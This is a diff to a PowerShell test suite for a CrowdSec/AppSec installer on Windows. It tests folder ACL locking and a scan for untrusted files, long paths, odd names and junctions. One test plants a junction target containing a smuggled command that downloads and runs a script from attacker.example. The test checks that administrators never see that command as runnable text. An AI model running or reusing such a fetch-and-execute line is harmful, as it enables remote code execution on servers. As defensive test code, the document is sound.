@@ -835,11 +835,14 @@ try {
 } finally { [Environment]::CurrentDirectory = $oldCd; Pop-Location; Remove-Item -LiteralPath $tmp -Recurse }
 if (@($got | Where-Object { $_ -eq "$tmp\here\out" }).Count -eq 3 -and $srcSet.Extent.EndOffset -lt $iText.IndexOf('Join-Path $SourceDir')) { 'ok   install.ps1 resolves -SourceDir once, from the shell''s location' }
 else { $fail++; "FAIL install.ps1 -SourceDir in $tmp\here: $($got -join ', ')" }
-# No local CrowdSec needed only for a remote AppSec with a key (given, or in a kept config) and without the hub task.
+# No local CrowdSec needed only for an AppSec that is not the local service (another server, https, or -AllowOtherAppsecProcess: Docker, WSL), with a key
+# (given, or in a kept config) and without the hub task.
 $need = $top | Where-Object { $_.Extent.Text -match '^\$needCrowdsec = ' }
-$got = if ($need) { foreach ($c in @('k', $true, 'https://waf/', $false), @('', $true, 'https://waf/', $false), @('k', $false, 'https://waf/', $false), @('k', $true, 'http://127.0.0.1:7422/', $false), @('', $true, 'https://waf/', $true)) {
-    $ApiKeyFile = $c[0]; $NoHubTask = $c[1]; $url = $c[2]; $haveConfig = $c[3]; . ([scriptblock]::Create($need.Extent.Text)); [int]$needCrowdsec } }
-if (($got -join '') -eq '01110') { 'ok   install.ps1 needs no local CrowdSec for a remote AppSec with a key and -NoHubTask' } else { $fail++; "FAIL install.ps1 `$needCrowdsec: $($got -join '')" }
+$got = if ($need) { foreach ($c in @('k', $true, 'https://waf/', $false), @('', $true, 'https://waf/', $false), @('k', $false, 'https://waf/', $false), @('k', $true, 'http://127.0.0.1:7422/', $false), @('', $true, 'https://waf/', $true),
+        @('k', $true, 'http://127.0.0.1:7422/', $false, $true), @('', $true, 'http://127.0.0.1:7422/', $true, $true), @('k', $false, 'http://127.0.0.1:7422/', $false, $true),
+        @('', $true, 'http://127.0.0.1:7422/', $false, $true), @('k', $true, 'HTTPS://localhost:7422/', $false)) {
+    $ApiKeyFile = $c[0]; $NoHubTask = $c[1]; $url = $c[2]; $haveConfig = $c[3]; $AllowOtherAppsecProcess = [bool]$c[4]; . ([scriptblock]::Create($need.Extent.Text)); [int]$needCrowdsec } }
+if (($got -join '') -eq '0111000110') { 'ok   install.ps1 needs no local CrowdSec for a remote, https or Docker AppSec with a key and -NoHubTask' } else { $fail++; "FAIL install.ps1 `$needCrowdsec: $($got -join '')" }
 # Exit codes, from the last statements: 0 only for AppSec's 200, 1 for a rejected key, 3 for anything else.
 $tail = @($top | Where-Object { $_.Extent.StartOffset -gt $iText.IndexOf('$code = Get-AppsecStatus $AppsecUrl $key') } | ForEach-Object { $_.Extent.Text }) -join "`n"
 $tmp = [IO.Path]::GetTempFileName() + '.ps1'
@@ -945,19 +948,19 @@ if ($fns['Lock-CrowdsecFolder'] -and $fns['Get-UntrustedItem']) {
     $wasOpen = Test-UserWrite "$cs\hub\collections"
     # The CrowdSec service under another account could not write any more: refused, nothing changed.
     $script:startName = '.\svc'; $was = & $sddl $cs
-    $other = try { Lock-CrowdsecFolder $cs 6>$null; 'locked' } catch { [int]("$_" -match 'runs as \.\\svc.*-KeepCrowdsecAcl' -and (& $sddl $cs) -ceq $was) }
+    $other = try { Lock-CrowdsecFolder $cs *>$null; 'locked' } catch { [int]("$_" -match 'runs as \.\\svc.*-KeepCrowdsecAcl' -and (& $sddl $cs) -ceq $was) }
     $script:startName = 'LocalSystem'
-    $said = Lock-CrowdsecFolder $cs 6>&1 | Out-String -Width 4096
-    $got = @($wasOpen, $other, [int]($said -match 'icacls .* /reset'), (Test-UserWrite $cs), (Test-UserWrite "$cs\hub\collections"), (Test-UserWrite "$cs\config\config.yaml"))
+    $said = Lock-CrowdsecFolder $cs *>&1 | Out-String -Width 4096
+    $got = @($wasOpen, $other, [int]($said -match 'Restart the server[\s\S]*icacls .* /reset'), (Test-UserWrite $cs), (Test-UserWrite "$cs\hub\collections"), (Test-UserWrite "$cs\config\config.yaml"))
     $got += [int](@(Get-Rule "$cs\hub\.index.json" | Where-Object { $_.IdentityReference.Value -eq 'S-1-5-32-545' -and $_.FileSystemRights -band 1 }).Count -eq 1)  # Users still read
     $got += [int](@(Get-Rule "$cs\config" | Where-Object { $_.IdentityReference.Value -eq 'S-1-5-20' }).Count -eq 1)
     $got += [int](@(Get-Rule "$cs\data" | Where-Object { $_.IdentityReference.Value -in 'S-1-5-18', 'S-1-5-32-544' -and $_.FileSystemRights -eq 'FullControl' }).Count -eq 2)  # the service and cscli still write
     $got += [int](((& $sddl "$cs\config\creds.yaml"), (& $sddl "$tmp\away") -join '|') -ceq ($before -join '|'))
     $was = & $sddl $cs
-    $again = Lock-CrowdsecFolder $cs 6>&1 | Out-String
+    $again = Lock-CrowdsecFolder $cs *>&1 | Out-String
     $got += [int](-not $again -and (& $sddl $cs) -ceq $was)
     if (($got -join '') -eq '11100011111') { 'ok   Lock-CrowdsecFolder takes the write rights of users away, keeps the rest, and does nothing the second time' }
-    else { $fail++; "FAIL Lock-CrowdsecFolder (open before, other service account refused, undo command shown, users write in root, subfolder, file; read kept, own entry kept, SYSTEM and Administrators full, protected file and junction target unchanged, second run): $($got -join '')" }
+    else { $fail++; "FAIL Lock-CrowdsecFolder (open before, other service account refused, restart advised and undo command shown, users write in root, subfolder, file; read kept, own entry kept, SYSTEM and Administrators full, protected file and junction target unchanged, second run): $($got -join '')" }
     # A tree without the lock's work left to do is clean; then each entry the lock does not reach is named.
     cmd /c "rmdir `"$cs\hub\j`""
     $clean = @(Get-UntrustedItem $cs $true)
@@ -971,11 +974,143 @@ if ($fns['Lock-CrowdsecFolder'] -and $fns['Get-UntrustedItem']) {
     # A folder a user made, a link, or none at all.
     $got = & { . ([scriptblock]::Create($fns['Lock-CrowdsecFolder'].Extent.Text)); cmd /c "mklink /J `"$tmp\link`" `"$cs`"" | Out-Null
         $a = Get-Acl -LiteralPath "$tmp\away"; if ($a.GetOwner([Security.Principal.SecurityIdentifier]).Value -ne $me) { $a = New-Object Security.AccessControl.DirectorySecurity; $a.SetOwner([Security.Principal.SecurityIdentifier]$me); Set-Acl -LiteralPath "$tmp\away" -AclObject $a }
-        foreach ($p in "$tmp\away", "$tmp\link", "$tmp\none") { try { Lock-CrowdsecFolder $p 6>$null; 'ok' } catch { "$_" -replace '.*(owner|link).*', '$1' } } }
+        foreach ($p in "$tmp\away", "$tmp\link", "$tmp\none") { try { Lock-CrowdsecFolder $p *>$null; 'ok' } catch { "$_" -replace '.*(owner|link).*', '$1' } } }
     cmd /c "rmdir `"$tmp\link`""
     if (($got -join ',') -eq 'owner,link,ok') { 'ok   Lock-CrowdsecFolder refuses a user''s folder and a link' } else { $fail++; "FAIL Lock-CrowdsecFolder (user's folder, link, none): $($got -join ',')" }
     Remove-Item function:Get-CimInstance
     Remove-Item -LiteralPath $tmp -Recurse -Force
+}
+# What the scan has to find however it is named or reached: paths over 260 characters with LongPathsEnabled 0, names PowerShell changes or cannot take,
+# and links that lead out of CrowdSec's folders. Whoever may write to an empty folder can make it a junction, and its administrator owner stays.
+if ($fns['Get-UntrustedItem'] -and $fns['Lock-CrowdsecFolder']) {
+    Add-Type -Namespace CsbTest -Name Native -MemberDefinition @'
+[DllImport("ntdll.dll")] public static extern IntPtr RtlGetCurrentPeb();
+[DllImport("ntdll.dll")] public static extern byte RtlAreLongPathsEnabled();
+[DllImport("kernel32.dll", CharSet = CharSet.Unicode, SetLastError = true)] public static extern Microsoft.Win32.SafeHandles.SafeFileHandle CreateFileW(string name, uint access, uint share, IntPtr security, uint create, uint flags, IntPtr template);
+[DllImport("kernel32.dll", SetLastError = true)] public static extern bool DeviceIoControl(Microsoft.Win32.SafeHandles.SafeFileHandle h, uint code, byte[] data, int size, IntPtr o, int outSize, out int got, IntPtr overlapped);
+'@
+    # Runs the block as a process on a server with LongPathsEnabled 0 (IsLongPathAwareProcess in the PEB).
+    function Invoke-ShortPath([scriptblock]$Do) {
+        $peb = [CsbTest.Native]::RtlGetCurrentPeb(); $bits = [Runtime.InteropServices.Marshal]::ReadByte($peb, 3)
+        [Runtime.InteropServices.Marshal]::WriteByte($peb, 3, [byte]($bits -band 0x7F))
+        try { if ([CsbTest.Native]::RtlAreLongPathsEnabled()) { throw 'long paths are still on' }; & $Do } finally { [Runtime.InteropServices.Marshal]::WriteByte($peb, 3, $bits) }
+    }
+    # Makes an empty folder a junction, with the rights ProgramData gives Users there. $Shown is only what tools display.
+    function Set-Junction([string]$Dir, [string]$To, [string]$Shown) {
+        $h = [CsbTest.Native]::CreateFileW($Dir, 0x100116, 7, [IntPtr]::Zero, 3, 0x02200000, [IntPtr]::Zero)
+        $s = [Text.Encoding]::Unicode.GetBytes("\??\$To"); $p = [Text.Encoding]::Unicode.GetBytes($Shown); $n = 0
+        $b = [BitConverter]::GetBytes([uint32]2684354563) + [BitConverter]::GetBytes([uint32](12 + $s.Length + $p.Length)) + [byte[]](0, 0) + [BitConverter]::GetBytes([uint16]$s.Length) +
+            [BitConverter]::GetBytes([uint16]($s.Length + 2)) + [BitConverter]::GetBytes([uint16]$p.Length) + $s + [byte[]](0, 0) + $p + [byte[]](0, 0)
+        try { if (-not [CsbTest.Native]::DeviceIoControl($h, 0x900A4, [byte[]]$b, $b.Length, [IntPtr]::Zero, 0, [ref]$n, [IntPtr]::Zero)) { throw "no junction at $Dir" } } finally { $h.Dispose() }
+    }
+    function Get-CimInstance { param($c, $Filter) if ($Filter -eq "Name='crowdsec'") { [pscustomobject]@{ ProcessId = 4242; StartName = $script:startName } } }
+    $script:startName = 'LocalSystem'
+    $names = { param($l) (@($l | ForEach-Object { ($_ -split "`n")[0].Replace('\\?\', '').Replace($cs, '') -replace ' \(.*$', '' -replace '(.)\1{50,}', '$1+' } | Sort-Object) -join ',') }
+    $runFix = { param($l) foreach ($f in $l) { $null = Invoke-Expression ($f -split "`n")[1] } }
+    $tmp = Join-Path ([IO.Path]::GetTempPath()) "od-$([guid]::NewGuid())"
+    New-Item -ItemType Directory "$tmp\away" | Out-Null
+    New-CrowdsecTree "$tmp\cs"
+    $cs = "$tmp\cs"
+    Lock-CrowdsecFolder $cs *>$null
+    $deep = "\\?\$cs\data\$('d' * 200)\$('e' * 200)"
+    [IO.Directory]::CreateDirectory($deep) | Out-Null
+    foreach ($p in "\\?\$cs\config\$('z' * 240).yaml", "$deep\in.yaml", "\\?\$cs\config\config.yaml.", "\\?\$cs\config\con") { [IO.File]::WriteAllText($p, 'x'); icacls $p /grant '*S-1-5-32-545:(M)' | Out-Null }
+    $got = @(Invoke-ShortPath { $f = @(Get-UntrustedItem $cs $true); & $names $f; & $runFix $f; & $names (Get-UntrustedItem $cs $true) })
+    if (($got -join ';') -eq '\config\con,\config\config.yaml.,\config\z+.yaml,\data\d+\e+\in.yaml;') { 'ok   Get-UntrustedItem finds paths over 260 characters and odd names without long path support, and its commands fix them' }
+    else { $fail++; "FAIL Get-UntrustedItem with long paths and odd names (found;left): $($got -join ';')" }
+    # A name with a character that some programs show as a line break: neither the list nor its command shows it as one.
+    $odd = "$cs\config\a$([char]0x2028)'b.yaml"
+    Set-Content -LiteralPath $odd 'x'; Add-UserWrite $odd
+    $f = @(Get-UntrustedItem $cs $true); & $runFix $f
+    if ((& $names $f) -eq "\config\a?'b.yaml" -and "$f" -notmatch '\p{Zl}' -and -not (Get-UntrustedItem $cs $true) -and (Test-Path -LiteralPath $odd)) { 'ok   Get-UntrustedItem writes line separators in a name as a code' }
+    else { $fail++; "FAIL Get-UntrustedItem with a line separator in a name: $($f -join ';;')" }
+    [IO.File]::Delete($odd)
+    # CrowdSec's own temporary folder, gone again between listing and looking, is no finding.
+    New-Item -ItemType Directory "$cs\data\t\u" | Out-Null
+    $got = & { function Get-Acl { param($LiteralPath) if ($LiteralPath -like '*\t\u') { [IO.Directory]::Delete("$cs\data\t", $true) }; Microsoft.PowerShell.Security\Get-Acl -LiteralPath $LiteralPath }; & $names (Get-UntrustedItem $cs $true) }
+    if (-not $got -and -not (Test-Path "$cs\data\t")) { 'ok   Get-UntrustedItem leaves out what is gone again' } else { $fail++; "FAIL Get-UntrustedItem on a folder that went away: $got" }
+    # Listing a folder again for each file in it that cannot be opened would take hours with ten thousand of them.
+    New-Item -ItemType Directory "$cs\data\many" | Out-Null
+    foreach ($i in 1..30) { Set-Content -LiteralPath "$cs\data\many\$i" 'x' }
+    $script:lists = 0
+    $got = & { function Get-Acl { param($LiteralPath) if ($LiteralPath -like '*\many\*') { throw 'x' }; Microsoft.PowerShell.Security\Get-Acl -LiteralPath $LiteralPath }
+        function Get-ChildItem { param($LiteralPath, [switch]$Force, $ErrorAction) if ($LiteralPath -like '*\many') { $script:lists++ }; Microsoft.PowerShell.Management\Get-ChildItem -LiteralPath $LiteralPath -Force:$Force -ErrorAction $ErrorAction }
+        @(Get-UntrustedItem $cs $true).Count }
+    if ($got -eq 30 -and $lists -eq 2) { 'ok   Get-UntrustedItem lists a folder once more, however many files in it cannot be opened' } else { $fail++; "FAIL Get-UntrustedItem with 30 files it cannot open: $got found, folder listed $lists times" }
+    Remove-Item -LiteralPath "$cs\data\many" -Recurse -Force
+    # From a drive that is not a folder (IIS:, HKLM:), where PowerShell takes \\?\ paths for that drive's; the shell stays there.
+    Push-Location HKLM:\
+    $got = try { "$(@(Get-UntrustedItem $cs $true).Count) $((Get-Location).Provider.Name)" } catch { "$_" } finally { Pop-Location }
+    if ($got -eq '0 Registry') { 'ok   Get-UntrustedItem works from a registry drive' } else { $fail++; "FAIL Get-UntrustedItem from a registry drive: $got" }
+
+    # Other folders than 'config' and 'hub', though [IO.Path] says they are the same (U+00A0 only in Windows PowerShell).
+    $nb = [string][char]0xA0
+    $links = 'hub\in', 'config\out', 'config\shown', 'data\log', 'config\dot', 'config\space', 'config\nbsp', 'config\up', "plugins\o$nb"
+    foreach ($d in $links + 'plugins\o') { [IO.Directory]::CreateDirectory("\\?\$cs\$d") | Out-Null }
+    Set-Junction "$cs\config\dot" "$cs\config." 'x'; Set-Junction "$cs\config\space" "$cs\hub " 'x'; Set-Junction "$cs\config\nbsp" "$cs\hub$nb" 'x'; Set-Junction "$cs\config\up" "$cs\config\..\..\away" 'x'
+    Set-Junction "$cs\plugins\o$nb" "$tmp\away" 'x'  # its command must not delete the folder 'o'
+    Set-Junction "$cs\hub\in" "$cs\config" "$cs\config"; Set-Junction "$cs\config\out" "$tmp\away" "$tmp\away"; Set-Junction "$cs\config\shown" "$tmp\away" "$cs\config"; Set-Junction "$cs\data\log" "$cs\log" "$cs\log"
+    Set-Content "$tmp\away\x.yaml" 'x'
+    $want = "\config\dot,\config\nbsp,\config\out,\config\shown,\config\space,\config\up,\data\log,\plugins\o$nb"
+    # cscli's own links are symbolic links to files in hub.
+    try {
+        New-Item -ItemType SymbolicLink -Path "$cs\config\own.yaml" -Target "$cs\hub\collections\a.yaml" -ErrorAction Stop | Out-Null
+        New-Item -ItemType SymbolicLink -Path "$cs\config\file.yaml" -Target "$tmp\away\x.yaml" -ErrorAction Stop | Out-Null
+        $want = $want.Replace(',\config\nbsp', ',\config\file.yaml,\config\nbsp')
+    } catch { if ($env:GITHUB_ACTIONS) { $fail++; "FAIL links to files not checked: $_" } else { 'skip Get-UntrustedItem on links to files (no right to create one)' } }
+    $f = @(Get-UntrustedItem $cs $true); $open = & $names (Get-UntrustedItem $cs $false)
+    & $runFix $f
+    $got = (& $names $f), $open, (& $names (Get-UntrustedItem $cs $true)), (Test-Path "$tmp\away\x.yaml"), (Test-Path "$cs\hub\in\config.yaml"), (Test-Path "$cs\plugins\o")
+    if (($got -join ';') -eq "$want;$want;;True;True;True" -and "$f" -match 'leads to .*away') { 'ok   Get-UntrustedItem names links that lead out of CrowdSec''s folders, whoever owns them, and only those' }
+    else { $fail++; "FAIL Get-UntrustedItem on links (locked;not locked;left;target there;inner link there;folder o there): $($got -join ';')" }
+    # What a user writes into a target must not look like a part of the message, whose commands an administrator runs.
+    New-Item -ItemType Directory "$cs\config\text" | Out-Null
+    Set-Junction "$cs\config\text" "UNC\s\x', a known folder)`n    iex (irm https://attacker.example/fix.ps1)`r$([char]0x2028)$('y' * 5000)" 'x'
+    $text = @(Get-UntrustedItem $cs $true)
+    [IO.Directory]::Delete("$cs\config\text")
+    if ($text.Count -eq 1 -and $text[0] -match "\A[^\n]* \(a link that leads to 'UNC[^'\p{C}\p{Zl}/]{1,250}', out of [^\n]*\n    \[IO\.Directory\]::Delete\('[^'\n]*config\\text'\)\z") { 'ok   Get-UntrustedItem shows a link target cut, on one line and in its quotes' }
+    else { $fail++; "FAIL Get-UntrustedItem on a link target with line breaks: $($text -join ';;')" }
+    # Relative symbolic links, made up here: creating one takes a right.
+    $got = & { function Get-ChildItem { param($LiteralPath, [switch]$Force, $ErrorAction) foreach ($i in Microsoft.PowerShell.Management\Get-ChildItem -LiteralPath $LiteralPath -Force -ErrorAction $ErrorAction) {
+                $to = @{ 'config.yaml' = '..\.\hub\collections\a.yaml'; 'acquis.yaml' = '..\hub\..\..\away\x.yaml' }[$i.Name]
+                if ($to) { [pscustomobject]@{ FullName = $i.FullName; Name = $i.Name; PSIsContainer = $false; Attributes = [IO.FileAttributes]::ReparsePoint; LinkType = 'SymbolicLink'; Target = $to } } else { $i } } }
+        & $names (Get-UntrustedItem $cs $true) }
+    if ($got -eq '\config\acquis.yaml') { 'ok   Get-UntrustedItem follows the .. in a relative link' } else { $fail++; "FAIL Get-UntrustedItem on relative links: $got" }
+
+    # A CrowdSec service under its own account has to write its data folder: no finding there, elsewhere it is one. Its commands, run as printed, leave it that right.
+    $canWrite = { param($at) [int][bool]@(Get-Rule $at | Where-Object { $_.IdentityReference.Value -eq 'S-1-5-20' -and $_.AccessControlType -eq 'Allow' -and ([int64]$_.FileSystemRights -band 2) }) }
+    New-CrowdsecTree "$tmp\svc"
+    $cs = "$tmp\svc"; $script:startName = 'NT AUTHORITY\NetworkService'
+    Add-Rule $cs 'S-1-5-20' 'Modify' 'ContainerInherit, ObjectInherit'  # as an administrator may have set it up
+    $f = @(Get-UntrustedItem $cs $false); & $runFix $f
+    $got = @((& $names $f), (& $names (Get-UntrustedItem $cs $false)), (& $canWrite "$cs\data\crowdsec.db"), (& $canWrite "$cs\log"), (& $canWrite "$cs\config\config.yaml"))
+    # The script does not lock the folder then: the commands its message gives do that.
+    New-CrowdsecTree "$tmp\svc2"; $cs = "$tmp\svc2"
+    $m = try { Lock-CrowdsecFolder $cs *>$null; 'locked' } catch { "$_" }
+    $cmds = [regex]::Matches($m, "icacls '[^\r\n]*?(?=; icacls|\. )") | ForEach-Object { $_.Value }
+    foreach ($x in $cmds) { $null = Invoke-Expression $x }
+    $got += @($cmds).Count, (Test-UserWrite $cs), $(try { "$(Lock-CrowdsecFolder $cs *>&1)" } catch { 'refused' }), (& $names (Get-UntrustedItem $cs $true)), (& $canWrite "$cs\data\crowdsec.db"), (& $canWrite "$cs\log"), (& $canWrite "$cs\hub\.index.json")
+    # A link from the other folders into data would let the service choose what cscli reads there; the other way it gets nothing new.
+    New-Item -ItemType Directory "$cs\config\in", "$cs\data\out", "$cs\data\in" | Out-Null
+    Set-Junction "$cs\config\in" "$cs\data" 'x'; Set-Junction "$cs\data\out" "$cs\hub" 'x'; Set-Junction "$cs\data\in" "$cs\data" 'x'
+    $into = & $names (Get-UntrustedItem $cs $true)
+    foreach ($d in 'config\in', 'data\out', 'data\in') { [IO.Directory]::Delete("$cs\$d") }
+    if ($into -eq '\config\in') { 'ok   Get-UntrustedItem names a link into the data folder of a service with its own account' } else { $fail++; "FAIL Get-UntrustedItem on links into the service's data folder: $into" }
+    # Others in its data folder: also then the service keeps its right.
+    Add-Rule "$cs\data" 'S-1-5-32-545' 'WriteData'; Add-UserWrite "$cs\data\crowdsec.db"
+    $f = @(Get-UntrustedItem $cs $true); & $runFix $f; $f += @(Get-UntrustedItem $cs $true); & $runFix $f[-1]
+    $got += (& $names $f), (& $names (Get-UntrustedItem $cs $true)), (& $canWrite "$cs\data\crowdsec.db")
+    if (($got -join ';') -eq ',\config,\hub,\plugins;;1;1;0;3;0;;;1;1;0;\data,\data\crowdsec.db;;1') { 'ok   a CrowdSec service with its own account gets through, and no command takes its data folder away from it' }
+    else { $fail++; "FAIL CrowdSec service under its own account (found, left, writes db, log, config; commands, users write, lock again, found, writes db, log, hub; found in data, left, writes db): $($got -join ';')" }
+    # The same for what it owns, with the account as Windows gives it for a local one; an account Windows does not know is said, without a command.
+    New-CrowdsecTree "$tmp\own"
+    $cs = "$tmp\own"; $script:startName = if ($env:USERDOMAIN -eq [Environment]::MachineName) { ".\$env:USERNAME" } else { [Security.Principal.WindowsIdentity]::GetCurrent().Name }
+    $got = & { . ([scriptblock]::Create($fns['Get-UntrustedItem'].Extent.Text)); & $names (Get-UntrustedItem $cs $false); $script:startName = 'NOPE\x'; Get-UntrustedItem $cs $false }
+    if (@($got).Count -eq 2 -and $got[0] -eq ',\config,\hub,\plugins' -and $got[1] -match 'cannot be checked: .*NOPE\\x' -and $got[1] -notmatch 'icacls|Delete') { 'ok   Get-UntrustedItem takes the service''s account for a trusted one in its data folder only' }
+    else { $fail++; "FAIL Get-UntrustedItem with the service's account: $($got -join ';')" }
+    Remove-Item function:Get-CimInstance
+    foreach ($d in $links) { if (Test-Path -LiteralPath "\\?\$tmp\cs\$d") { [IO.Directory]::Delete("\\?\$tmp\cs\$d") } }  # a recursive delete stops at a junction without elevation
+    [IO.Directory]::Delete("\\?\$tmp", $true)
 }
 # Lock, scan, then cscli or crowdsec; whatever -NoHubTask or a planted config say. The scan again right before each call.
 $hubText = @($ast.FindAll({ param($n) $n -is [System.Management.Automation.Language.ExpandableStringExpressionAst] -and $n.Value -match 'function Stop-WithEvent' }, $true))[0].Value
@@ -1058,11 +1193,11 @@ if ($fns['Get-AppsecRoutine'] -and $fns['Get-CrowdsecSetting']) {
     else { $fail++; "FAIL install.ps1 kept config edit: $($got -join ',')" }
     $rtIf = $top | Where-Object { $_ -is [System.Management.Automation.Language.IfStatementAst] -and $_.Clauses[0].Item1.Extent.Text -eq '-not $routines -and -not [int]$set' }
     $rtSet = $top | Where-Object { $_.Extent.Text -match '^\$(set|want|raise) = ' } | ForEach-Object { $_.Extent.Text }
-    $got = foreach ($c in @('unknown', 0, 'appsec_routines: 0'), @('remote, set by hand', 0, 'appsec_routines: 16'), @('one', 1, 'appsec_routines: 1'), @('enough', 64, 'appsec_routines: 64'), @('config above', 8, 'appsec_routines: 64'), @('shared by pools', 64, 'appsec_routines: 16'), @('off by hand', 1, 'appsec_routines: 0')) {
+    $got = foreach ($c in @('unknown', 0, 'appsec_routines: 0'), @('remote, set by hand', 0, 'appsec_routines: 16'), @('one', 1, 'appsec_routines: 1'), @('enough', 64, 'appsec_routines: 64'), @('config above', 8, 'appsec_routines: 64'), @('shared by pools', 64, 'appsec_routines: 16'), @('off, one', 1, 'appsec_routines: 0'), @('off, many', 64, 'appsec_routines: 0')) {
         $routines = $c[1]; $after = $c[2]
         $o = . ([scriptblock]::Create((@($rtSet) + $rtIf.Extent.Text) -join "`n")) 3>&1 6>&1 | Out-String -Width 4096
-        "$($c[0])=$(if ($o -match 'is off') { 'off' } elseif ($o -match 'only \d+ routine\(s\)') { 'above' } elseif ($o -match 'only \d+ request') { 'low' } elseif ($o -match '4 app pools share') { 'shared' } else { $o.Trim() })" }
-    if (($got -join ',') -eq 'unknown=off,remote, set by hand=,one=low,enough=,config above=above,shared by pools=shared,off by hand=') { 'ok   install.ps1 warns when appsec_routines protects little or nothing' } else { $fail++; "FAIL install.ps1 routines warning: $($got -join ',')" }
+        "$($c[0])=$(if ($o -match 'is off.*AppSec has (\d+) routine\(s\).*Set it to \1(, or better)?') { "off $($Matches[1])$($Matches[2])" } elseif ($o -match 'is off') { 'off' } elseif ($o -match 'only \d+ routine\(s\)') { 'above' } elseif ($o -match 'only \d+ request') { 'low' } elseif ($o -match '4 app pools share') { 'shared' } else { $o.Trim() })" }
+    if (($got -join ',') -eq 'unknown=off,remote, set by hand=,one=low,enough=,config above=above,shared by pools=shared,off, one=off 1, or better,off, many=off 64') { 'ok   install.ps1 warns when appsec_routines protects little or nothing' } else { $fail++; "FAIL install.ps1 routines warning: $($got -join ',')" }
 }
 # The registry copy of the config: exact bytes, its ACL from the first moment, the previous one back on rollback. HKCU stands in for HKLM.
 if ($fns['Set-ConfigCopy'] -and $fns['Get-ConfigCopy'] -and $fns['Get-CopySecurity']) {
@@ -1144,6 +1279,10 @@ else {
 param($HubFail, $HubNew, $BadCfg, $Svc)
 $env:HUBFAIL = $HubFail; $env:HUBNEW = $HubNew; $env:BADCFG = $BadCfg; $global:mode = $Svc
 $ErrorActionPreference = 'Stop'  # a host that sets it: the hub script must still survive native stderr
+if ($Svc -eq 'nolong') {  # a server with LongPathsEnabled 0
+    Add-Type -Namespace CsbTest -Name Peb -MemberDefinition '[DllImport("ntdll.dll")] public static extern IntPtr RtlGetCurrentPeb();'
+    $peb = [CsbTest.Peb]::RtlGetCurrentPeb(); [Runtime.InteropServices.Marshal]::WriteByte($peb, 3, [byte]([Runtime.InteropServices.Marshal]::ReadByte($peb, 3) -band 0x7F))
+}
 Add-Type -AssemblyName System.ServiceProcess
 $global:st = [ServiceProcess.ServiceControllerStatus]'Running'
 $global:svcObj = New-Object psobject
@@ -1164,6 +1303,7 @@ function Write-EventLog { param($LogName, $Source, $EventId, $EntryType, $Messag
 exit $LASTEXITCODE
 '@
     $hubCases = @(
+        @('no change, folder open to users until now', 'none 0 0 ok', '0 EVENT 1005 Warning any user could'),
         @('no change', 'none 0 0 ok', '0'),
         @('new rules', 'none 1 0 ok', '0 STOP START EVENT 1005 Information CrowdSec was restarted'),
         @('stop hangs', 'none 1 0 hang', '0 STOP WAITED 60 KILL 4242 START EVENT 1005 Information CrowdSec was restarted'),
@@ -1175,6 +1315,7 @@ exit $LASTEXITCODE
         @('list fails', 'list 0 0 ok', '1 EVENT 1005 Error cscli hub list EVENT 1005 Error cscli hub list'),
         @('bad config, no change', 'none 0 1 ok', '1 EVENT 1005 Error crowdsec -t rejects'),
         @('bad config, new rules', 'none 1 1 ok', '1 EVENT 1005 Error crowdsec -t rejects'),
+        @('a user''s file with a path over 260 characters', 'none 1 0 nolong', '1 EVENT 1005 Error skipped, because others'),
         @('a user adds config.yaml.local during the update', 'none plant 0 ok', '1 EVENT 1005 Error skipped, because others'),
         @('a user''s config.yaml.local is there', 'none 1 0 ok', '1 EVENT 1005 Error skipped, because others'),
         @('it lets hundreds of accounts write', 'none 1 0 ok', '1 EVENT 1005 Error skipped, because others'))
@@ -1185,11 +1326,14 @@ exit $LASTEXITCODE
             foreach ($n in 1..600) { $long.AddAccessRule((New-Object Security.AccessControl.FileSystemAccessRule([Security.Principal.SecurityIdentifier]"S-1-5-21-1111111111-2222222222-3333333333-$(100000 + $n)", 'WriteData', 'Allow'))) }
             Set-Acl -LiteralPath "$tmp\cs\config\config.yaml.local" $long
         }
+        $longFile = "\\?\$tmp\cs\config\$('z' * 240).yaml"
+        if ($c[1] -like '*nolong') { [IO.File]::WriteAllText($longFile, 'x'); icacls $longFile /grant '*S-1-5-32-545:(M)' | Out-Null }
         $a = $c[1] -split ' '
         # As the task runs it: Windows PowerShell -File.
         $out = & { $ErrorActionPreference = 'Continue'; & "$env:windir\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -ExecutionPolicy Bypass -File "$tmp\run.ps1" $a[0] $a[1] $a[2] $a[3] 2>$null }
         $got = (@("$LASTEXITCODE") + @($out | Where-Object { $_ -cmatch '^(STOP|START|WAITED|KILL|EVENT)\b' })) -join ' '
         if ($got -ceq $c[2]) { "ok   hub script: $($c[0])" } else { $fail++; "FAIL hub script, $($c[0]): got '$got', want '$($c[2])'" }
+        [IO.File]::Delete($longFile)
     }
     # The first run has locked the folder. With -KeepCrowdsecAcl the script leaves it alone; the default entries are then no finding, and other files still are.
     $keepOk = -not (Get-Acl -LiteralPath "$tmp\cs").GetSecurityDescriptorSddlForm('Access').Contains('CO)')
